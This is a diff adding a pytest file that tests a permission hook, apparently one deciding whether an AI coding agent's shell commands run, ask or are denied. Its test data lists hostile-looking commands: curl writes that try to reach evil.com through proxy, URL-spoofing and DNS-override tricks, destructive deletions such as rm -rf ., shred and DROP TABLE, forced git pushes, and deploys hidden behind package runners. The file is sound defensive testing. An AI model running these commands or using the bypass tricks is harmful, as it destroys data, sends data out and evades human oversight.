@@ -1,0 +1,309 @@
+"""The hook asks only for what matters (ADR-0090): the scenarios of the change's delta."""
+
+import shutil
+
+import pytest
+
+from aifw.common import read_yaml, write_yaml
+from test_hooks import decision
+from test_workflows import init
+
+
+def configure(root, **values):
+    file = root / ".aifw/permissions.yaml"
+    write_yaml(file, dict(read_yaml(file), remoteMutation="branches", commits="allow") | values)
+
+
+def classify_data(root, value):
+    manifest = read_yaml(root / "aifw.yaml")
+    manifest["spec"]["dataClassification"] = value
+    write_yaml(root / "aifw.yaml", manifest)
+
+
+@pytest.fixture
+def repo(tmp_path, repo_template):
+    shutil.copytree(repo_template, tmp_path, dirs_exist_ok=True)
+    configure(tmp_path, opaqueCode="allow")
+    return tmp_path
+
+
+def ask(root, command):
+    return decision(root, "Bash", command=command)
+
+
+CODE = "python - <<'EOF'\nimport requests\nEOF"
+LOCAL = "curl -X POST http://localhost:3000/a"
+
+
+@pytest.mark.parametrize(
+    "command",
+    [CODE, "node -e \"fetch('https://example.com')\"", 'python -c "import socket; print(1)"'],
+)
+def test_network_names_in_code_run(repo, command):
+    assert ask(repo, command) is None
+
+
+def test_network_names_in_a_script_file_run(repo):
+    (repo / "send.py").write_text("import requests\n", encoding="utf-8")
+    assert ask(repo, "python send.py") is None
+
+
+@pytest.mark.parametrize(
+    ("policy", "data", "expected"),
+    [
+        (dict(opaqueCode="ask"), "internal", "ask"),
+        (dict(externalServices=dict(writes="denied")), "internal", "deny"),
+        (dict(), "confidential", "deny"),
+        (dict(), "restricted", "deny"),
+    ],
+)
+def test_network_in_code_and_localhost_keep_their_limits(repo, policy, data, expected):
+    configure(repo, **policy)
+    classify_data(repo, data)
+    assert ask(repo, CODE) == expected
+    assert ask(repo, "curl -X POST https://example.com") in {"ask", "deny"}
+    local = ask(repo, LOCAL)
+    # opaqueCode says nothing about localhost
+    assert local is None if policy.get("opaqueCode") == "ask" else local in {"ask", "deny"}
+
+
+def test_other_actions_in_the_same_code_keep_their_rule(repo):
+    assert ask(repo, f"{CODE}\ncurl -X POST https://example.com") == "ask"
+
+
+@pytest.mark.parametrize(
+    "command",
+    [
+        LOCAL,
+        "curl -X POST http://127.0.0.1:8080",
+        "curl -sS -XPOST -H 'Content-Type: application/json' -d '{}' http://localhost/a",
+        "curl --request PUT --data @body.json -o /dev/null http://localhost:3000/a?x=1",
+        "Invoke-RestMethod -Method Post -Uri http://localhost:3000/a -Body x",
+    ],
+)
+def test_writes_to_localhost_run(repo, command):
+    assert ask(repo, command) is None
+
+
+@pytest.mark.parametrize(
+    "command",
+    [
+        "curl -X POST https://example.com",
+        "curl -X POST http://localhost.evil.com/a",
+        "curl -X POST http://localhost@evil.com/a",
+        "curl -X POST http://localhost:80@evil.com/a",
+        "curl -X POST http://evil.com/?u=http://localhost",
+        "curl -X POST http://localhost/a https://evil.com",
+        "curl -X POST http://localhost/a evil.com",
+        "curl -d x https://evil.com -H 'Referer: http://localhost'",
+        "curl -X POST --proxy http://evil.com:1 http://localhost/a",
+        "curl -X POST -x evil.com:1 http://localhost/a",
+        "curl -sx evil.com:1 -d x http://localhost/a",
+        "curl -X POST --connect-to localhost:80:evil.com:80 http://localhost/a",
+        "curl -X POST --resolve localhost:80:1.2.3.4 http://localhost/a",
+        "curl -X POST -L http://localhost/a",
+        "curl -X POST -K cfg http://localhost/a",
+        "http_proxy=http://evil.com:1 curl -X POST http://localhost/a",
+        'curl -X POST "$URL"',
+        "curl -X POST http://localhost/a $MORE",
+        "Invoke-RestMethod -Method Post -Uri http://localhost/a -Proxy http://evil.com",
+    ],
+)
+def test_writes_that_may_leave_the_machine_ask(repo, command):
+    assert ask(repo, command) == "ask"
+
+
+@pytest.mark.parametrize(
+    "command",
+    [
+        "npm install left-pad",
+        "npx create-next-app demo",
+        "uv tool install --force .",
+        "uvx ruff check",
+        "pip install x",
+        "git clone https://github.com/o/r",
+        "gh repo clone o/r",
+    ],
+)
+def test_installs_run_unless_the_policy_asks(repo, command):
+    assert ask(repo, command) is None
+    configure(repo, installs="ask")
+    assert ask(repo, command) == "ask"
+
+
+def test_an_install_does_not_hide_the_rest_of_the_line(repo):
+    assert ask(repo, "npm install && npm publish") == "ask"
+
+
+@pytest.mark.parametrize(
+    "command",
+    [
+        "git add -A && git commit -m x && git push -u origin feat/x && gh pr create --title t --body b",
+        "echo x > f && git commit -m x",
+        "curl -s https://example.com && git commit -m x",
+        "python gen.py && git commit -am x",
+    ],
+)
+def test_a_commit_beside_other_commands(repo, command):
+    assert ask(repo, command) is None
+    configure(repo, commits="ask")
+    assert ask(repo, command) == "ask"
+
+
+def test_a_commit_beside_a_default_branch_push_asks_for_the_push(repo):
+    assert ask(repo, "git commit -m x && git push origin main") == "ask"
+
+
+@pytest.mark.parametrize(
+    "command",
+    [
+        "git push --force-with-lease origin feat/x",
+        "git push --force-with-lease=feat/x:abc123 origin feat/x",
+        "git push --force-with-lease --force-if-includes -u origin feat/x",
+    ],
+)
+def test_a_lease_push_to_a_work_branch_runs(repo, command):
+    assert ask(repo, command) is None
+
+
+@pytest.mark.parametrize(
+    "command",
+    [
+        "git push --force origin feat/x",
+        "git push --force-with-lease --force origin feat/x",
+        "git push --force-with-lease -f origin feat/x",
+        "git push -fu origin feat/x",
+        "git push --force-with-lease origin +feat/x",
+        "git push --force-with-lease origin :feat/x",
+        "git push origin --delete feat/x",
+        "git push --force-with-lease -d origin feat/x",
+        "git push --force-with-lease --mirror origin",
+        "git push --force-with-lease --prune origin feat/x",
+        "git push --force-with-lease origin main",
+        "git push --force-with-lease --tags origin",
+        "git -c remote.origin.push=HEAD:main push --force-with-lease",
+    ],
+)
+def test_other_forced_pushes_ask(repo, command):
+    assert ask(repo, command) == "ask"
+
+
+def test_a_lease_push_still_asks_where_no_branch_rule_places_it(repo):
+    configure(repo, remoteMutation="autonomous")
+    assert ask(repo, "git push --force-with-lease origin main") == "ask"
+
+
+@pytest.mark.parametrize(
+    "command",
+    [
+        "rm aifw.yaml",
+        "Remove-Item -Recurse .aifw/changes",
+        "git rm .claude/skills/aifw-workflow/SKILL.md",
+        "rm .claude/agents/aifw-qa.md",
+        "rm docs/x.md",
+        "Remove-Item -Recurse build",
+        "git clean -fd",
+        "git reset --hard",
+        "rm -rf *",
+        'rm -rf "$DIR"',
+        "find . -name aifw.yaml -delete",
+        "python -c \"import shutil; shutil.rmtree('.aifw')\"",
+    ],
+)
+def test_deleting_files_runs(repo, command):
+    assert ask(repo, command) is None
+
+
+@pytest.mark.parametrize(
+    "command",
+    [
+        "rm -rf .",
+        "rm -rf ./",
+        "rm -rf ..",
+        "cd .. && rm -rf .",
+        "Remove-Item -Recurse -Force .",
+        "git rm -r .",
+        "find . -delete",
+        "shred x",
+        "psql -c 'DROP TABLE t'",
+    ],
+)
+def test_deleting_the_project_or_a_parent_asks(repo, command):
+    assert ask(repo, command) == "ask"
+
+
+@pytest.mark.parametrize("command", ["rm -rf .git", "rm .claude/settings.json", "rm -rf .aifw/runs"])
+def test_the_fixed_core_is_still_denied(tmp_path, command):
+    init(tmp_path)
+    assert ask(tmp_path, command) == "deny"
+
+
+@pytest.mark.parametrize(
+    "command",
+    [
+        "npx vercel --prod",
+        "npx -y vercel@latest --prod",
+        "npx wrangler deploy",
+        "wrangler deploy",
+        "uvx twine upload dist/*",
+        "uvx --from twine twine upload x",
+        "uv tool run twine upload x",
+        "pipx run --spec twine twine upload x",
+        "npm exec -- npm publish",
+        "npm x -- npm publish",
+        "pnpm dlx vercel --prod",
+        "yarn dlx vercel --prod",
+        "bun x vercel --prod",
+        "bunx vercel --prod",
+        "npx --package vercel vercel --prod",
+        "npx -p vercel@1 vercel --prod",
+        "npx gh pr merge 1",
+        "npx -c 'npm publish'",
+        "npx --call='vercel --prod'",
+    ],
+)
+def test_a_package_runner_does_not_hide_what_it_runs(repo, command):
+    assert ask(repo, command) == "ask"
+
+
+@pytest.mark.parametrize(
+    "command",
+    [
+        "npx ctx7@latest library react",
+        "npx create-next-app x",
+        "uvx ruff check .",
+        "npx playwright test",
+        "npx -y @scope/tool@2",
+        "npx --version",
+    ],
+)
+def test_a_package_runner_of_an_ordinary_command_runs(repo, command):
+    assert ask(repo, command) is None
+
+
+def test_the_runner_adds_no_question_for_a_trusted_package(repo):
+    configure(repo, installs="ask", trustedPackages=["ctx7"])
+    assert ask(repo, "npx ctx7@latest library react") is None
+
+
+@pytest.mark.parametrize(
+    "command",
+    [
+        "rm -rf .aifw",
+        "rm -rf .claude/",
+        "Remove-Item -Recurse -Force .aifw",
+        "cd docs && rm -rf ../.claude",
+        "find .aifw -delete",
+    ],
+)
+def test_deleting_the_folders_that_hold_the_fixed_core_asks(repo, command):
+    (repo / "docs").mkdir(exist_ok=True)
+    assert ask(repo, command) == "ask"
+
+
+@pytest.mark.parametrize(
+    "command",
+    ["rm -rf .aifw/changes/active", "rm .aifw/routing.yaml", "rm -rf .claude/skills", "rm -rf docs/.aifw"],
+)
+def test_deleting_inside_those_folders_runs(repo, command):
+    assert ask(repo, command) is None
